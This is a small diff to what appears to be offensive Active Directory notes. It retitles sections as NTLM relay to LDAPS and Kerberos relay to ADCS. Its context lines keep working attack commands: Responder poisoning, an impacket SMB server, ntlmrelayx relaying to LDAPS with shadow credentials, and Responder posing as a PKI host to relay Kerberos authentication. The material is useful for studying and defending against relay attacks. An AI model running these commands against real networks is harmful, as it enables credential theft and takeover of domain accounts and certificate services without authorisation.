@@ -11,7 +11,7 @@ Requirements:
 * Searching for a non-existing SMB share in the "map network drive" browsing window.
 * Searching for a non-existing SMB share from the "add network location" window.
 
-NTLM relay
+NTLM relay to LDAPS
 ```bash
 # 1. Start Responder with SMB OFF
 sudo responder -I eth0 
@@ -22,7 +22,7 @@ sudo impacket-smbserver synacktiv . -smb2support -username somename -password an
 #3. Start ntkmrelay to LDAPS
 python3 ntlmrelayx.py -t ldaps://<dc-ip> --shadow-credentials --no-smb-server
 ```
-Kerberos relay
+Kerberos relay to ADCS
 ```bash
 #1. On the attacker machine – Responder with LLMNR poisoner active and no HTTP/SMB servers
 python3 Responder.py -I eth0 -N 'ad01-pki'
